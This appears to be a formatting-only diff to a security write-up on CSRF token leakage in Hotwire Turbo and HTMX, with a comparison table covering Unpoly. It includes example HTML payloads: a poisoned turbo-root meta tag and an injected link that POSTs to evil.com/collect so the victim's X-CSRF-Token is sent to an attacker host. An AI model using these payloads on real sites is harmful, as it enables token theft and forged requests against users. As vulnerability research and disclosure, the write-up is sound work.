@@ -15,14 +15,17 @@ Turbo intercepts link clicks, sends same-origin links via `fetch()`, auto-attach
 **Vulnerability:** Turbo doesn't validate turbo-root is relative or same-origin.
 
 1. Poison turbo-root:
+
    ```html
    <meta name="turbo-root" content="https://evil.com">
    ```
 
 2. Inject link:
+
    ```html
    <a href="https://evil.com/collect" data-turbo-method="POST">Click here</a>
    ```
+
 3. Victim click → Turbo matches against poisoned turbo-root → `fetch()` attaches `X-CSRF-Token` to cross-origin POST.
 4. Use stolen token against any endpoint validating via `X-CSRF-Token`.
 
@@ -31,6 +34,7 @@ Turbo intercepts link clicks, sends same-origin links via `fetch()`, auto-attach
 ## Variant 2: HTMX — hx-headers Cascade
 
 Docs recommend `hx-headers` on `<body>`:
+
 ```html
 <body hx-headers='{"X-CSRFToken": "secret_token_value"}'>
   ...
@@ -46,7 +50,7 @@ HTMX doesn't restrict inherited headers to same-origin → injected link sends i
 ## Variant 3: Method Override via HOTW Attributes
 
 | Framework | Attribute | Effect |
-| ---|---|---|
+| --- | --- | --- |
 | Hotwire Turbo | `data-turbo-method="POST"` | Link click sends POST |
 | HTMX | `hx-post="..."`, `hx-put="..."`, `hx-delete="..."` | Link triggers arbitrary method |
 | Unpoly | `up-method="POST"` | Link click sends POST |
@@ -74,7 +78,7 @@ HTMX doesn't restrict inherited headers to same-origin → injected link sends i
 ## Framework Summary
 
 | Framework | CSRF Token Source | Vulnerable Mechanism |
-|---|---|---|
+| --- | --- | --- |
 | Hotwire Turbo | `<meta name="csrf-token">` auto-attached as `X-CSRF-Token` | turbo-root accepts external URLs |
 | HTMX | `hx-headers` on ancestor | Headers cascade to cross-origin links |
 | Unpoly | `up-headers` attribute | Tested safe — restricts cross-origin inheritance |
